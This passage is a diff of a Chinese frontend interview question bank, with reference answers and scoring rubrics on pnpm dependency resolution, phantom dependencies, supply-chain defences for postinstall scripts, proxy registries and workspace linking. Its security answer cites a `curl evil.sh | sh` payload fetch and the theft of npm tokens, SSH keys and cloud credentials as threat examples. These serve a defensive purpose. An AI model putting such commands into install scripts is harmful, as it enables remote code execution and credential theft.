+- `pnpm list --depth=Infinity` 或直接分析 `pnpm-lock.yaml`：统计同一包名出现几个版本，找出"版本爆炸"节点。
+- 检查 `.npmrc`：是否直连 npmjs（网络慢），还是走了企业代理（排除网络因素后再查解析）。
 
 ### peerDependencies 冲突为何拖慢解析
 
-pnpm 对 peerDependencies 的处理非常严格：
+pnpm 对 peer 的处理是严格的：同一个包在不同的 peer 依赖组合下会被安装为不同的"虚拟包"，目录形如 `.pnpm/foo@1.0.0(react@18.2.0)(react-dom@18.2.0)`。
 
-- 当多个依赖对同一个 peer 要求不同版本范围时，pnpm 需要为每种组合生成不同的“虚拟依赖包”（virtual store entries）。
-- 例如 `react@18` 被 A 依赖，`react@17` 被 B 依赖，A 和 B 的子依赖又分别有自己的 peer，组合数量会指数级增长。
-- 这就是常说的 “peer dependency hell”，会显著增加 lockfile 体积和解析时间。
+- 若项目里 React 存在 17/18 两个 major，依赖 React 的每个库都要按组合各生成一份虚拟目录，组合数随 peer 数量近似指数增长。
+- 每份虚拟目录都要写入 lockfile、建立链接，lockfile 体积和解析时间随之膨胀——这就是 peer dependency hell 对安装性能的直接影响。
 
-### 优化手段
+### 优化手段（不破坏业务代码）
 
-1. **统一版本**：
-   - 在 Monorepo 根目录通过 `packageExtensions` 或 `peerDependencyRules` 强制统一 peer 版本。
-   - 例如 pnpm 的 `.npmrc` 中设置 `strict-peer-dependencies=false` 仅作为临时降级，不能替代版本治理。
+1. 收敛版本：
 
-2. **使用 overrides**：
-   
-   ~~~json
-   "pnpm": {
-     "overrides": {
-       "lodash": "^4.17.21",
-       "react": "$react"
-     }
-   }
-   ~~~
-   
-   这样可以将所有子依赖的 lodash 强制指向单一版本。
+```json
+{
+  "pnpm": {
+    "overrides": {
+      "lodash": "^4.17.21",
+      "react": "$react"
+    }
+  }
+}
+```
 
-3. **逐步升级**：
-   - 对无法立即升级的遗留包，使用 aliases（如 `npm:lodash@^4`）过渡。
-   - 将冲突最严重的依赖列为技术债，排期统一升级。
+把所有传递依赖的 lodash 强制指向单一版本；`$react` 表示跟随直接依赖的版本。
 
-4. **缓存与并行**：
-   - 确保 CI 使用 `pnpm store` 缓存。
-   - 开启 `prefer-workspace-packages`、`dedupe-peer-dependents` 等优化选项。
+2. Monorepo 内用 pnpm catalogs 统一公共依赖版本，从源头避免子包各写各的范围。
+3. 对确知兼容的 peer 警告，用 `pnpm.peerDependencyRules.allowedVersions` 精确放宽个别组合，而不是全局关掉检查。
+4. 开启 `dedupe-peer-dependents`（pnpm 9 起默认开启），把可复用的 peer 组合去重，显著减少虚拟目录数量。
+5. 定期 `pnpm dedupe` 收敛 lockfile；CI 缓存 pnpm store（key 用 lockfile 哈希），避免重复下载。
 
-### 最佳实践
+### 验证与防回潮
 
-- 每周运行一次 `pnpm dedupe` 或 `pnpm install --resolution-only` 清理 lockfile。
-- 在 PR 中监控 lockfile 行数变化，行数激增时强制 review。
-- 对核心依赖（React、Vue、lodash 等）建立“单一版本策略”。
+- 优化后跑全量构建与测试：overrides 强压版本可能让某些库运行在未声明兼容的版本上。
+- 在 PR 检查中监控 `pnpm-lock.yaml` 行数与单包版本数，激增时强制人工 review。
+
 
 **评分维度**：
 - 能列出定位版本冲突的工具命令（25%）
@@ -3279,10 +3576,12 @@ pnpm 对 peerDependencies 的处理非常严格：
 - 能提出 lockfile 治理与监控机制（15%）
 
 **常见错误**：
-- 只盲目加 `--force` 或 `strict-peer-dependencies=false`，不解决根本冲突。
-- 认为版本冲突只影响 bundle 体积，忽视安装解析性能。
-- 不清楚 `pnpm overrides` 与 yarn `resolutions` 的语法差异。
-- 升级 major 版本时没有回归测试计划。
+
+- 不看 lockfile 数据就把锅甩给网络，盲目调 `network-concurrency`，而真正的大头是 peer 组合膨胀。
+- 用 `strict-peer-dependencies=false` 或 `--force` 压制警告，版本分裂继续恶化，虚拟包越积越多。
+- 把 yarn 的 `resolutions` 写法原样搬进 pnpm（或反过来），配置放错层级导致根本不生效。
+- overrides 强压版本后不跑回归测试，某个库在不兼容的 React 版本上运行到生产才暴露。
+
 
 **延伸追问**：
 - `pnpm.peerDependencyRules.allowedVersions` 与 `overrides` 分别在什么场景下使用？
@@ -3317,44 +3616,29 @@ pnpm 通过严格依赖树和 hard link 大幅减少了幽灵依赖（phantom de
 
 **参考答案**：
 
+先说结论：pnpm 的严格依赖树能杜绝"新的"幽灵依赖，但挡不住迁移残留和人为放开 hoisting；检测靠静态扫描 + 运行时验证，防回潮靠 CI 门禁。
+
 ### 为什么 pnpm 项目仍可能有幽灵依赖
 
-- **历史迁移残留**：旧项目从 npm/yarn 迁移到 pnpm 时，某些代码仍 `import` 了被间接安装的包。
-- **hoisting 配置**：开启了 `shamefully-hoist=true` 或 `.npmrc` 中 `public-hoist-pattern[]=*` 会临时把依赖提到顶层。
-- **工具链兼容**：某些构建工具或 IDE 插件会自行解析依赖，掩盖了未声明引用的问题。
-- **Monorepo 跨包引用**：子包 A 依赖了子包 B，但 B 的某个依赖被 A 直接引用，却没有在 A 的 package.json 中声明。
+- 迁移残留：从 npm/yarn Classic 迁来的代码里，历史上能"蹭到"的间接依赖引用仍然写得通——尤其迁移期为了跑通临时开了提升。
+- 人为放开：`shamefully-hoist=true` 会把所有依赖提升到根 `node_modules`；`public-hoist-pattern[]=*eslint*` 会把匹配的包提升到虚拟 store 的公共目录（`.pnpm/node_modules`），项目代码同样可以解析到。
+- Monorepo 跨包引用：子包 A 依赖子包 B，代码里直接 import 了 B 的某个依赖，而 A 的 package.json 没声明——根 workspace 层面的依赖可能恰好能解析到它。
+- 工具链掩盖：部分构建工具/Jest 预设自带模块解析兜底，本地能跑，CI 干净环境就炸。
 
 ### 扫描工具与方法
 
-- **eslint-plugin-import / eslint-plugin-node**：
-  - 规则 `import/no-extraneous-dependencies` 可强制要求所有 `import` 的包必须在 package.json 中声明。
-  - 对 Monorepo 需要配置 `import/resolver` 识别 `workspace:` 协议。
+- ESLint 规则 `import/no-extraneous-dependencies`（eslint-plugin-import）：要求所有被 import 的包必须在最近的 package.json 中声明，Monorepo 下配合 resolver 识别 workspace 链接。
+- `depcheck` / `knip`：批量扫描未使用依赖与缺失声明的依赖，适合作为定期体检。
+- 运行时验证：在子包目录执行 `pnpm exec node -e "require('some-pkg')"`，未声明的包在严格结构下会直接抛 `Cannot find module`。
+- 迁移期专项动作：先关闭 `shamefully-hoist` 跑一遍全量安装 + 构建 + 测试，让所有隐式引用一次性暴露。
 
-- **depcheck / knip**：
-  - 扫描未使用依赖和缺失依赖。
-  - 可结合 pnpm workspace 配置，识别跨包引用问题。
+### 修复流程与防回潮
 
-- **pnpm 自身命令**：
-  - `pnpm exec node -e "require('foo')"` 在项目根目录执行，可验证 foo 是否为显式依赖。
-  - 结合 `--dir` 参数在子包中逐一验证。
+1. 补声明：把缺失的包加到**真正 import 它的那个子包**的 `dependencies`/`devDependencies`，版本范围参考实际依赖树中解析到的版本。
+2. 清冗余：扫描出的"声明了但没引用"的包一并移除。
+3. 收口子：移除 `.npmrc` 中遗留的 `shamefully-hoist` 和过宽的 `public-hoist-pattern`，只保留明确需要提升的包（如某些 eslint 插件生态）。
+4. 上门禁：`import/no-extraneous-dependencies` 设为 error 级；CI 执行 `pnpm install --frozen-lockfile` + 构建 + depcheck，任一失败即阻断合并。
 
-- **CI 脚本**：
-  - 在 PR 中运行 `depcheck` 并将结果上传为评论或门禁。
-
-### 修复与防回潮
-
-1. **补声明**：将被直接引用但未声明的包加入对应子包的 `dependencies`/`devDependencies`。
-2. **移除冗余**：如果某个依赖只是被间接使用且代码未引用，从 package.json 移除。
-3. **关闭 hoist**：在 `.npmrc` 中移除 `shamefully-hoist` 和过度宽松的 `public-hoist-pattern`。
-4. **门禁**：
-   - ESLint `no-extraneous-dependencies` 设为 error。
-   - CI 中运行 `pnpm install --frozen-lockfile` + `depcheck` + 构建，任一失败即阻断。
-
-### 最佳实践
-
-- 迁移到 pnpm 时，先关闭 shamefully-hoist 跑一遍全量构建/测试，让幽灵依赖暴露出来。
-- 对 Monorepo 子包，明确每个包的 `dependencies` 边界，禁止跨包“蹭依赖”。
-- 定期（如每迭代一次）运行 depcheck 并清理结果。
 
 **评分维度**：
 - 能解释 pnpm 项目仍出现幽灵依赖的原因（25%）
@@ -3363,10 +3647,12 @@ pnpm 通过严格依赖树和 hard link 大幅减少了幽灵依赖（phantom de
 - 能结合 Monorepo 场景说明（15%）
 
 **常见错误**：
-- 认为用了 pnpm 就自动杜绝幽灵依赖，忽视迁移和 hoist 配置。
-- 扫描到缺失依赖后只加在根目录 package.json，没加到真正引用的子包。
-- 开启 `shamefully-hoist` 作为长期方案，而不是临时过渡。
-- ESLint 规则配在 warn 级别，无法阻断新代码引入幽灵依赖。
+
+- 认为"换了 pnpm 幽灵依赖就自动清零"：迁移期残留引用加上 hoisting 配置，旧问题原样保留。
+- depcheck 扫出缺失依赖后图省事加到 Monorepo 根 package.json：应该加到真正引用它的子包，否则子包独立发布/构建时仍然缺依赖。
+- 把 `no-extraneous-dependencies` 配成 warn 级别，新代码持续引入幽灵依赖而无人感知。
+- 为兼容某个老工具长期开着 `shamefully-hoist`，等于放弃 pnpm 的依赖隔离，还误以为问题已解决。
+
 
 **延伸追问**：
 - 如果某个包必须被 hoist 到顶层（如原生模块），应如何配置 `public-hoist-pattern`？
@@ -3401,45 +3687,31 @@ pnpm 通过严格依赖树和 hard link 大幅减少了幽灵依赖（phantom de
 
 **参考答案**：
 
-### 常见攻击形式
+核心认知：`preinstall`/`install`/`postinstall` 会在依赖安装时以当前用户权限执行任意代码——你安装的每一个传递依赖都在你的机器上跑代码，这是供应链攻击性价比最高的入口。
 
-- **远程命令执行**：`postinstall` 中执行 `curl | sh` 或下载二阶段恶意脚本。
-- **环境信息窃取**：读取 `~/.npmrc`、`.env`、SSH key、AWS credentials 并外发。
-- **源码污染**：修改本地文件、在构建产物中注入后门。
-- **依赖替换**：安装时动态修改 lockfile 或替换 node_modules 中其他包的内容。
-- **挖矿/勒索**：借安装脚本在开发者机器或 CI  runner 上运行恶意负载。
+### 典型攻击形式
 
-### 企业级防御分层
+- 凭据窃取：读取 `~/.npmrc`、`.env`、SSH 私钥、云厂商凭证（AWS/GCP），通过 HTTPS/DNS 外发。`~/.npmrc` 里的 publish token 被偷后可进一步发布恶意版本，形成蠕虫式扩散。
+- 远程执行与持久化：`curl evil.sh | sh` 拉取二阶段载荷，写 crontab/启动项。
+- 构建投毒：修改 `node_modules` 中其他包的代码、篡改 lockfile、向构建产物注入后门（如针对 webpack 构建过程的恶意 loader）。
+- CI 定向攻击：CI runner 上往往挂着 `NPM_TOKEN`、`GITHUB_TOKEN` 等高权限 secrets，postinstall 脚本读取环境变量即可打包外发。
+- 真实案例：event-stream（2018）、coa/rc/ua-parser-js（2021）被劫持后在安装脚本中窃取凭据或挖矿。
 
-1. **Registry 层**：
-   - 使用私有 registry / 代理，所有包必须经过安全扫描与审批。
-   - 启用 Sigstore provenance、签名验证，拒绝无来源证明的包。
+### 企业级分层防御
 
-2. **CI 层**：
-   - 默认设置 `ignore-scripts=true` 或 `npm config set ignore-scripts true`。
-   - 安装阶段与构建阶段分离：先用 `--ignore-scripts` 安装，再在受控沙箱中按需执行特定脚本。
-   - CI runner 使用最小权限、无 secret 挂载、网络 egress 受限。
-
-3. **运行时/开发机层**：
-   - 开发者本地安装时也建议 `--ignore-scripts`，需要时再手动执行。
-   - 使用容器或虚拟机隔离开发环境，避免敏感文件被读取。
-
-4. **治理层**：
-   - 维护“允许执行 postinstall 的包白名单”，原生模块（如 `esbuild`、`sharp`）需走审批流程。
-   - 监控依赖新增/升级 PR，对新增 postinstall 脚本做人工 review。
-   - 使用 `npm pack --dry-run` 或 `pnpm publish` 前检查包内 scripts 字段。
+1. Registry 层：所有安装走企业私有代理 registry，新包先扫描后放行；对带安装脚本的包单独标记、重点审查。
+2. CI 层：
+   - 默认 `ignore-scripts=true`（`.npmrc` 或 CLI 参数），安装与构建分阶段。
+   - CI runner 最小权限、secrets 按需挂载、限制出网（egress 白名单）。
+   - 确需脚本的包走白名单显式执行：pnpm 用 `onlyBuiltDependencies`（package.json 中列出允许构建的包，默认全部不执行安装脚本），yarn Berry 用 `trustedDependencies`，npm 生态可引入 `@lavamoat/allow-scripts` 做白名单管理。
+3. 开发机层：同样默认 `--ignore-scripts`，需要构建原生模块时 `pnpm rebuild sharp` 按需触发。
+4. 治理层：新增依赖审批时检查其 `scripts` 字段；依赖升级 PR 若新增/变更安装脚本必须人工 review；audit/SCA 工具接入 CI 门禁。
 
 ### 安全使用原生模块
 
-- 优先选择提供预编译 binary 的包，避免本地编译。
-- 对必须执行 postinstall 的包，在 CI 中显式运行：`pnpm rebuild esbuild`。
-- 用 `onlyBuiltDependencies`（pnpm）或 `trustedDependencies` 精确控制哪些包可以运行安装脚本。
+- 优先选提供预编译二进制的包（esbuild、sharp 等），避免本地 node-gyp 编译。
+- 用白名单机制精确放行，而不是为装一个包把 `ignore-scripts` 全局关掉。
 
-### 最佳实践
-
-- 在 `.npmrc` 中配置 `ignore-scripts=true` 作为默认策略。
-- 将 `npm audit`、`pnpm audit`、SCA 工具纳入 CI 门禁。
-- 对关键依赖建立 SBOM，记录每个包的 scripts 与来源。
 
 **评分维度**：
 - 能列举 postinstall 相关的具体攻击形式（30%）
@@ -3448,10 +3720,12 @@ pnpm 通过严格依赖树和 hard link 大幅减少了幽灵依赖（phantom de
 - 能提出治理与审计机制（10%）
 
 **常见错误**：
-- 认为“只装官方知名包”就足够，忽视 popular package 被劫持的案例。
-- 在 CI 中直接 `npm install` 而不加 `--ignore-scripts`。
-- 对所有 postinstall 一刀切禁用，导致原生模块无法安装，影响开发效率。
-- 没有白名单和审批流程，任何人都可以引入带脚本的依赖。
+
+- 认为"只用知名大包就安全"：event-stream、ua-parser-js 都是千万级周下载量的包，维护者账号被盗后通过安装脚本投毒。
+- CI 直接 `npm install` 且 runner 挂载着 `NPM_TOKEN`，等于把所有传递依赖的安装脚本和发布凭据关在同一个房间里。
+- 为装 esbuild 把 `ignore-scripts` 整体关掉，而不是用 `onlyBuiltDependencies` 白名单精确放行。
+- 只审查直接依赖的 scripts 字段：恶意脚本通常刻意藏在三四层传递依赖里逃避 review。
+
 
 **延伸追问**：
 - 如果某个依赖的 postinstall 脚本必须运行，如何在 CI 中审查其内容？
@@ -3486,63 +3760,49 @@ pnpm 通过严格依赖树和 hard link 大幅减少了幽灵依赖（phantom de
 
 **参考答案**：
 
+核心设计：所有项目的安装流量收敛到一个企业代理 registry，代理层统一做缓存去重、安全扫描和准入控制，上游只回源官方 registry。
+
 ### 总体架构
 
-~~~
+```text
 开发者 / CI
     │
     ▼
-企业内部 npm 代理（Verdaccio / Nexus / Artifactory / cnpmcore）
-    │
-    ├── 本地元数据缓存（package.json 索引）
-    ├── 本地 tarball 缓存（按 content hash 去重）
-    ├── 安全扫描模块（CVE / 许可证 / 恶意行为）
-    └── 审批与黑名单策略
+企业代理 Registry（Verdaccio / Nexus / Artifactory / cnpmcore）
+    ├── 元数据缓存（packument，带 TTL）
+    ├── tarball 缓存（按内容哈希去重，跨项目共享）
+    ├── 扫描与准入（CVE / 许可证 / 安装脚本 / typosquatting）
+    └── 权限与审计（scope 隔离、发布审批、访问日志）
     │
     ▼
-上游 registry（npmjs / 其他私有 registry）
-~~~
+上游 registry（registry.npmjs.org / 其他私有源）
+```
 
-### 全局缓存与去重
+### 缓存与跨项目去重
 
-- **content-addressable 缓存**：tarball 按 SHA-512 命名存储，同一文件只保留一份，跨项目复用。
-- **元数据缓存**：缓存 registry 返回的 package manifest，设置 TTL 减少上游查询。
-- **uplink 配置**：Verdaccio 中配置多个 uplink（npmjs + 内部 registry），按优先级回源。
-- **离线模式**：CI 使用 `--offline` 或 registry 提供离线 tarball，保证构建不依赖外网。
+- tarball 按内容哈希（integrity）落盘，同一文件全公司只存一份；50+ 项目装同一个 lodash 只回源一次。
+- 元数据缓存设合理 TTL：平衡"新版本可见性"与"上游压力"，热门票数据可主动预热。
+- uplink 配置多个上游并设超时/失败转移（Verdaccio 的 `max_fails`、`fail_timeout`），上游抖动不影响安装。
 
 ### 安全与治理
 
-- **白名单/黑名单**：
-  - 新包首次下载时自动触发扫描，命中 CVE 或恶意特征的包进入黑名单，所有项目禁止安装。
-  - 维护“允许自动下载包”白名单，敏感包（如访问文件系统、网络的 postinstall 脚本）需人工审批。
+- 白名单/黑名单：新包首次下载触发异步扫描，命中恶意特征进黑名单全公司阻断；高权限包（带 postinstall、访问网络/文件系统）入待审批队列。
+- integrity 校验：缓存入库前校验 tarball 哈希与上游元数据一致，防止脏 tarball 长期驻留缓存污染所有下游。
+- scope 隔离：内部包强制 `@company/*` scope，且代理配置该 scope 只解析内部源、绝不回源公共 registry——这是防 dependency confusion 的关键。
+- 许可证：缓存层集成许可证识别，命中禁用清单（GPL/AGPL 等按企业策略）阻断下载并通知法务流程。
 
-- **签名与 provenance**：
-  - 对内部发布包要求 Sigstore provenance 或企业内部签名。
-  - 拒绝无签名或签名失效的包进入缓存。
+### 工具链集成
 
-- **许可证合规**：
-  - 缓存层集成 license-checker，标记 GPL/AGPL/自定义冲突许可证。
-  - 与法务系统联动，未经授权许可证的包阻断下载。
-
-### 与工具链集成
-
-- **.npmrc / .yarnrc / .pnpmfile.cjs**：
-  - 统一配置 `registry=https://npm.mycompany.com`，禁止项目级覆盖。
-  - 使用 `engine-strict`、`lockfileVersion` 等约束统一工具版本。
-
-- **CI**：
-  - 默认 `--ignore-scripts` + 代理 registry。
-  - 构建前校验 lockfile 中所有 resolved URL 都指向企业内部域名。
-
-- **监控**：
-  - 统计热门包下载量、缓存命中率、扫描拦截次数。
-  - 异常行为（如短时间内大量下载未使用过的包）触发告警。
+- 统一 `.npmrc`：所有项目 `registry=` 指向代理；CI 中校验 lockfile 里的 `resolved` 域名全部属于企业域名，发现直连公共源的 lockfile 拒绝合并。
+- 认证：`//registry.company.com/:_authToken` 走 SSO/短期 token；本地与 CI 使用不同权限的账号（CI 只读 + 发布走专门流水线账号）。
+- 高可用：存储用 S3/MinIO 共享后端，多实例 + 负载均衡；代理宕机时的降级策略（只读模式用缓存顶住，禁止回源穿透）。
 
 ### 选型建议
 
-- 中小团队：Verdaccio 轻量、插件丰富、易二次开发。
-- 大型企业：Sonatype Nexus / JFrog Artifactory，支持多语言仓库与细粒度权限。
-- 超大规模：基于 cnpmcore 自研，深度定制扫描与审批流程。
+- 中小团队：Verdaccio，轻量、插件生态好、二开成本低。
+- 大型企业多语言：Nexus / Artifactory，统一管理 npm/Docker/Maven，权限细。
+- 超大规模或深度定制：基于 cnpmcore 自研，把扫描、审批、指标做成一等公民。
+
 
 **评分维度**：
 - 能画出代理 Registry 的整体架构（25%）
@@ -3551,10 +3811,12 @@ pnpm 通过严格依赖树和 hard link 大幅减少了幽灵依赖（phantom de
 - 能说明与 npmrc/CI/监控的集成方式（25%）
 
 **常见错误**：
-- 把代理 Registry 当成简单缓存，不做安全扫描和来源验证。
-- 允许项目随意切换 registry，破坏统一治理。
-- 忽略 tarball 内容校验，缓存了被篡改的包。
-- 没有监控和命中率指标，无法评估缓存效果。
+
+- 把代理 registry 只当缓存用，不在入库前做 integrity 校验：上游被污染一次，脏 tarball 在缓存里服务全公司几个月。
+- 允许项目各自 `npm config set registry` 绕过代理：统一入口形同虚设，扫描和审计全部失效。
+- 内部包不用独立 scope：同名公共包被抢注后，解析优先级配置不当时直接装到恶意包（dependency confusion）。
+- 单节点部署无备份无降级预案，代理宕机当天全公司 CI 停摆。
+
 
 **延伸追问**：
 - 如果代理 Registry 宕机，CI 如何保证构建不中断？
@@ -3586,52 +3848,28 @@ pnpm 通过严格依赖树和 hard link 大幅减少了幽灵依赖（phantom de
 
 **参考答案**：
 
-### package.json 标准化
+标准化要回答三个问题：声明怎么写（package.json 规范）、版本怎么锁（lockfile 管理）、组织怎么落（工具与流程）。只发文档不配门禁的规范化一定会烂尾。
 
-1. **统一字段规范**：
-   - `engines` 强制 node / pnpm 版本，配合 `engine-strict=true`。
-   - `packageManager` 字段声明具体版本（如 `pnpm@8.15.0`），避免不同成员使用不同管理器。
-   - `type`、`sideEffects`、`exports`、`files` 统一规范，减少发布产物不一致。
+### package.json 规范
 
-2. **依赖分类清晰**：
-   - 运行时依赖放 `dependencies`，构建/测试工具放 `devDependencies`。
-   - 插件/组件库的宿主依赖必须放 `peerDependencies`，并配 `peerDependenciesMeta`。
-   - 禁止把 `dependencies` 当“万能桶”。
+1. 环境约束统一：`engines` 声明 Node 版本并开 `engine-strict`；`packageManager` 字段（如 `pnpm@9.15.0`）配合 Corepack 强制全团队同一包管理器同一版本。
+2. 依赖分类清晰：运行时依赖进 `dependencies`，构建测试工具进 `devDependencies`，库的宿主依赖进 `peerDependencies` 并用 `peerDependenciesMeta` 标记可选；CI 里用 `depcheck`/`knip` 防止错位。
+3. scripts 命名统一：`dev/build/test/lint/typecheck` 全组织一致，CI 模板才能复用；版本与发布相关脚本只允许通过统一工具（changesets 等）触发，禁止手动 `npm version`。
+4. 库项目额外约定：`files`、`sideEffects`、`exports` 写法统一，避免发布产物参差。
 
-3. **Scripts 命名统一**：
-   - 约定 `build`、`test`、`lint`、`typecheck`、`release` 等标准命令名。
-   - 使用 `npm-run-all2` / `concurrently` 组合复杂任务，避免 scripts 过长。
+### lockfile 管理
 
-### lockfile 标准化
+- 必须提交 Git；应用项目在 `.gitattributes` 中把 lockfile 标为 `merge=union` 或 linguist-generated，减少 review 噪音。
+- CI 一律严格模式：`npm ci` / `yarn install --frozen-lockfile` / `pnpm install --frozen-lockfile`，禁止 CI 改写 lockfile。
+- 升级流程：依赖变更必须独立 PR（不与业务代码混合），由 Renovate/Dependabot 自动发起，人工 review + 全量测试后合并；lockfile 冲突一律用包管理器重新生成，禁止手工编辑。
 
-- **必须提交 Git**，并设置 `.gitattributes` 减少 diff 噪音。
-- **CI 严格模式**：
-  - npm：`npm ci`
-  - yarn：`yarn install --frozen-lockfile`
-  - pnpm：`pnpm install --frozen-lockfile`
-- **更新流程**：
-  - 依赖升级必须通过独立 PR，附带 `pnpm-lock.yaml` 或 `package-lock.json` 变更。
-  - 使用 Renovate/Dependabot 自动提 PR，但需人工 review 并跑完全量测试。
+### 组织级落地
 
-### 组织级治理
+- 共享配置包：`@company/eslint-config`、`@company/tsconfig` 等以版本化包的形式分发，升级可追溯。
+- Monorepo 内用 pnpm catalogs 集中管理公共依赖版本，消除子包范围漂移。
+- 准入与度量：新增依赖登记（用途、许可证、维护状态）；每月看依赖总数、重复版本数、lockfile 冲突次数、过时依赖占比，碎片化严重的列专项收敛。
+- 用 `@manypkg/cli` 在 CI 中检查 Monorepo 版本不一致与依赖分类错误，把规范变成会失败的检查项。
 
-- **共享配置包**：
-  - `@company/eslint-config`、`@company/tsconfig`、`@company/prettier-config` 统一代码风格。
-  - 通过 `catalog:`（pnpm v9+）统一 Monorepo 公共依赖版本。
-
-- **依赖审批流程**：
-  - 新增依赖需在内部系统登记，说明用途、许可证、体积、维护活跃度。
-  - 高风险包（如带 postinstall 脚本）需安全团队审批。
-
-- **度量和复盘**：
-  - 每月统计各仓库依赖数量、重复版本数、lockfile 冲突次数。
-  - 对碎片化严重的依赖制定统一升级计划。
-
-### 最佳实践
-
-- 制定《前端依赖管理规范》文档，并在 onboarding 中培训。
-- 使用 `@manypkg/cli` 检查 Monorepo 中版本不一致和依赖类型错误。
-- 禁止本地手动修改 lockfile，所有变更通过包管理器命令生成。
 
 **评分维度**：
 - 能从 package.json 字段、依赖分类、scripts 命名等角度提出规范（35%）
@@ -3640,10 +3878,12 @@ pnpm 通过严格依赖树和 hard link 大幅减少了幽灵依赖（phantom de
 - 能结合自身项目经验举例（10%）
 
 **常见错误**：
-- 只发文档不落地，缺少工具和 CI 门禁。
-- 允许不同仓库使用不同包管理器或版本，导致 lockfile 格式混乱。
-- 把 lockfile 加入 .gitignore，导致构建不可复现。
-- 依赖升级 PR 不做回归测试，直接合并。
+
+- 规范停在 Wiki 文档层：没有 lint 规则和 CI 门禁，三个迭代后没人遵守。
+- 同一组织混用 npm/yarn/pnpm，lockfile 格式互不兼容，CI 缓存与审计脚本要维护三套。
+- 依赖升级和业务改动混在一个 PR 里提交，线上出问题无法判断是代码还是依赖引起的。
+- 手工编辑 lockfile 解冲突：integrity 被破坏、版本被改错都没有任何机器校验兜底。
+
 
 **延伸追问**：
 - 如何说服业务团队配合统一依赖升级，而不是各自为政？
@@ -3696,44 +3936,39 @@ console.log(lib);
 
 **参考答案**：
 
-### 输出结果
+### 1. 输出结果
 
-~~~
+```text
 lib-v1
-~~~
+```
 
-### 链接机制
+### 2. pnpm 的链接机制
 
-pnpm 在 `packages/app/node_modules/@co/lib` 创建一个 **符号链接**，指向 `packages/lib` 的真实目录。
+`workspace:*` 声明后，pnpm 在 `packages/app/node_modules/@co/lib` 创建一个**符号链接，直接指向 workspace 内的源码目录** `packages/lib`（不经过全局 store、不复制文件）：
 
-具体结构近似：
-
-~~~
+```text
 packages/app/node_modules/
-  @co/lib -> ../../../lib
-~~~
+└── @co/
+    └── lib -> ../../../lib
+```
 
-因此 `require("@co/lib")` 会解析到 `packages/lib/index.js`，执行该模块得到字符串 `"lib-v1"`。
+`require("@co/lib")` 按 Node 解析规则找到 `packages/lib/package.json`，取其 `main` 字段 `index.js`，执行后导出字符串 `"lib-v1"`。正因为是符号链接，改 `lib/index.js` 后 app 侧立即生效，这是 workspace 开发体验的核心。
 
-### 修改 main 后的报错
+### 3. main 改为未编译的 src/index.ts 后的报错
 
-如果 `main` 改为 `"src/index.ts"`：
+抛 `SyntaxError`，而不是 `Cannot find module`。原因：
 
-- Node.js 默认不认识 `.ts` 文件，会尝试按 `.js`、`.json`、`.node` 等扩展名解析。
-- 最终抛出 `Error: Cannot find module 'src/index.ts'` 或 `Error: Cannot find module '@co/lib'`。
-- 即使文件存在，Node 也会因无法解析 TypeScript 语法而失败。
+- Node 的 CJS 加载器解析 `main: "src/index.ts"` 时文件是存在的，所以不会报"找不到模块"。
+- Node 对未知扩展名 `.ts` 会按 `.js` 加载器处理，把 TypeScript 源码当 JS 编译；遇到 TS 专有语法（如 `export const lib: string = ...` 的类型标注）直接抛语法错误，实测 Node 20 下为 `SyntaxError: Missing initializer in const declaration`。
+- 反过来更危险：如果该 `.ts` 文件恰好不含任何 TS 专有语法，它会被当 JS 正常执行，问题被掩盖到真正写了类型标注才爆发。
+- 补充边界：Node ≥ 22.6 可用 `--experimental-strip-types`、Node 23.6+ 默认开启类型剥离，该场景下简单 TS 能直接跑——但这是运行时新特性，库分发绝不能依赖消费者的 Node 版本。
 
 ### 正确做法
 
-- 在 lib 包内用 tsc/esbuild/swc 编译出 `.js` 产物，`main` 指向产物入口。
-- 或在 Monorepo 根目录配置 ts-node / tsx，让开发时直接运行 TypeScript。
-- 对发布包，`files` 字段应只包含编译产物，避免源码泄漏。
+- 子包用 tsc/tsup/esbuild 构建出产物，`main`/`exports` 指向 `dist`；`files` 只包含产物与类型声明。
+- 开发期想直接用 TS 源码，在消费侧用 tsx/ts-node 或 Monorepo 的构建编排（Turborepo 依赖拓扑构建）解决，而不是让 `main` 指向源码。
+- 发布时 pnpm 会把 `workspace:*` 自动替换为 lib 的真实版本号（如 `1.0.0`），无需手工维护。
 
-### 最佳实践
-
-- workspace 子包之间用 `workspace:*` 或 `workspace:^` 引用，发布时自动替换为真实版本。
-- 子包 `main`/`module`/`exports` 必须指向已编译产物，不能指向 TypeScript 源码。
-- 在 CI 中运行 `pnpm -r build` 确保所有子包产物已生成。
 
 **评分维度**：
 - 能正确判断输出结果（25%）
@@ -3742,10 +3977,12 @@ packages/app/node_modules/
 - 能给出 Monorepo 子包入口与构建规范（15%）
 
 **常见错误**：
-- 以为 workspace 引用会复制文件，不知道用的是软链接。
-- 认为 TypeScript 源码可以直接被 Node require。
-- 混淆 `workspace:*` 与 `workspace:^` 的语义差异。
-- 发布时未把 `main` 指向编译产物，导致消费者安装后无法运行。
+
+- 认为 `workspace:*` 会把子包复制或打包进 node_modules：实际是符号链接，源码改动即时可见，也因此不存在"装一份旧副本"的问题。
+- 认定 require 到 `.ts` 会报 `Cannot find module`：文件存在时 Node 按 JS 解析它，真实报错是 SyntaxError；说错错误类型会暴露没实际踩过坑。
+- 发布前忘了把 `main` 从 `src/index.ts` 换成产物路径，消费者一装就崩——发布流水线里应有 `npm pack` + 安装冒烟测试兜底。
+- 以为 `workspace:*` 可以原样发布到 registry：发布时它被替换为真实版本号，直接发布带 `workspace:` 协议的包会被 npm 拒绝。
+
 
 **延伸追问**：
 - `workspace:*` 在 `pnpm publish` 时会被替换成什么？
@@ -3777,40 +4014,34 @@ packages/app/node_modules/
 
 **参考答案**：
 
-### 应急响应流程
+软技能题建议用 STAR 结构讲一个完整事件：情境（Situation）、任务（Task）、行动（Action）、结果（Result），最后落到方法论沉淀。以下是一个可直接套用的回答骨架。
 
-1. **遏制影响**：
-   - 立即停止相关 CI pipeline，隔离受影响的 runner/机器。
-   - 回滚到上一个已知干净的 lockfile 版本，阻止恶意包继续扩散。
-   - 如果已发布到生产，启动版本回滚并通知业务方。
+### 情境与任务
 
-2. **取证分析**：
-   - 确定恶意包名称、版本、引入路径（是 package.json 直接依赖还是间接依赖）。
-   - 分析 postinstall 脚本行为：读取了哪些文件/环境变量、是否外发网络请求。
-   - 检查 CI runner 是否暴露了 NPM_TOKEN、AWS_KEY、GITHUB_TOKEN 等敏感变量。
